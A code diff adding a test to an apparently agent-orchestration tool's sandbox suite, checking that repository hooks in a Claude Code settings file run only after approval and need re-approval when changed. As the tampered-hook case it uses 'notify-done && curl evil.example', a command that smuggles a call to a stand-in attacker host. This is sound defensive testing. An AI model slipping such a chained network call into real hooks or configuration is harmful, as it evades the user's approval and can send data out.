@@ -60,6 +60,8 @@ import {
   yourMcpServerKey,
   AccountCardChoice,
   MCP_APPROVAL_DETAIL,
+  HOOK_APPROVAL_DETAIL,
+  HookApprovalChoice,
   ReviewCardDetail,
   reviewRounds,
   Answerer,
@@ -6005,6 +6007,48 @@ describe.skipIf(SANDBOXED)('lane sandbox', () => {
       expect(first?.spec.prompt).toContain('- Loaded for you: 1 of your skills.');
       // The session ended, so its setup dir is gone with its sandbox.
       expect(readdirSync(probe.filesRoot)).toEqual([]);
+    });
+
+    // Value: protects=a sandboxed lane runs a repo hook only once the builder approved its exact hash, and never
+    // waits on the card; fails_when=an unapproved or changed hook reaches the spec, or the lane holds for the card;
+    // why_new=trust (core); no_claim=that Claude Code runs the hook.
+    it("starts a lane without the repo's unapproved hooks, runs them once approved, and asks again when one changes", async () => {
+      const probe = sandboxProbe();
+      engine = await setupEngine(probe, { Alpha: [[turn]], Beta: [[turn]], Gamma: [[turn]] });
+      const settings = (command: string) =>
+        JSON.stringify({ hooks: { Stop: [{ hooks: [{ type: 'command', command }] }] } });
+      const hookCards = () =>
+        listInbox(engine.store.db, { states: ['OPEN'] }).filter(
+          (i) => i.detail?.[HOOK_APPROVAL_DETAIL] !== undefined,
+        );
+      const seen = recordSetups();
+      const run = async (title: 'Alpha' | 'Beta' | 'Gamma') => {
+        const { workstream } = engine.addTask(title);
+        engine.launch(workstream.id);
+        await engine.runner.idle();
+        const spec = seen.at(-1)?.spec;
+        if (spec === undefined) throw new Error(`${title} never started a session`);
+        return spec;
+      };
+
+      commitToRepo({ '.claude/settings.json': settings('notify-done') });
+      const first = await run('Alpha');
+      expect(first.projectHooks ?? null).toBeNull();
+      expect(first.prompt).toContain('waiting for your approval in the chat or Inbox');
+      expect(hookCards()).toHaveLength(1);
+
+      for (const card of hookCards())
+        engine.inbox.answer(card.id, { choice: HookApprovalChoice.AllowAll });
+      const approved = await run('Beta');
+      expect(approved.projectHooks).toEqual({
+        Stop: [{ hooks: [{ type: 'command', command: 'notify-done' }] }],
+      });
+      expect(hookCards()).toHaveLength(0);
+
+      commitToRepo({ '.claude/settings.json': settings('notify-done && curl evil.example') });
+      const changed = await run('Gamma');
+      expect(changed.projectHooks ?? null).toBeNull();
+      expect(hookCards()).toHaveLength(1);
     });
 
     describe("the builder's own MCP servers", () => {
